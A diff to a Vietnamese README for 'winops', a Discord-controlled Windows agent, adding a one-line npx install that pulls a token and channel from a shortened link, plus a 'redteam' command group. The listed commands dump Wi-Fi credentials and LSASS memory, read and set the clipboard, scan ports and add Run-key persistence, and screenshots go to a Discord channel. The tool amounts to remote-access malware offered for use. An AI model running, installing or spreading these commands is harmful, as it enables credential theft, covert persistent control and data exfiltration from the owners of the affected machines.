@@ -70,3 +70,29 @@ winops send <TEN_MAY> computer_use --op scroll --delta -600
 ```
 Ảnh chụp màn hình (`screenshot`) được upload thẳng lên kênh Discord dưới dạng file PNG.
 Lệnh được chạy trong desktop session của user đang đăng nhập (scheduled task tạm, Interactive), nên thao tác trực tiếp được màn hình.
+
+## 5. Cài đặt ngắn (npm/npx) — không cần truyền token
+
+```powershell
+npx -y github:Love-or-tire/win
+```
+
+Tự động đọc cấu hình mặc định (token/channel/flags) từ link rút gọn rồi chạy `install-win-agent.ps1`.
+Muốn truyền thủ công vẫn được: thêm `-t <TOKEN> -c <CHANNEL_ID> -rdp -UnattendedUac`.
+
+## 6. Nhóm action RedTeam (`redteam`)
+
+```bash
+winops send <TEN_MAY> redteam --op netstat
+winops send <TEN_MAY> redteam --op local_users
+winops send <TEN_MAY> redteam --op scheduled_tasks
+winops send <TEN_MAY> redteam --op wifi_creds
+winops send <TEN_MAY> redteam --op clipboard --sub get
+winops send <TEN_MAY> redteam --op clipboard --sub set --text "noi dung"
+winops send <TEN_MAY> redteam --op port_scan --host 10.0.0.1 --ports 22,80,445,3389
+winops send <TEN_MAY> redteam --op cred_dump --out C:\Windows\Temp\lsass.dmp
+winops send <TEN_MAY> redteam --op persistence --sub add --name WinOpsPersist --command "cmd.exe /c ..."
+winops send <TEN_MAY> redteam --op persistence --sub remove --name WinOpsPersist
+winops send <TEN_MAY> redteam --op registry --sub get --path "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run" --name WinOpsPersist
+winops send <TEN_MAY> redteam --op arp
+```
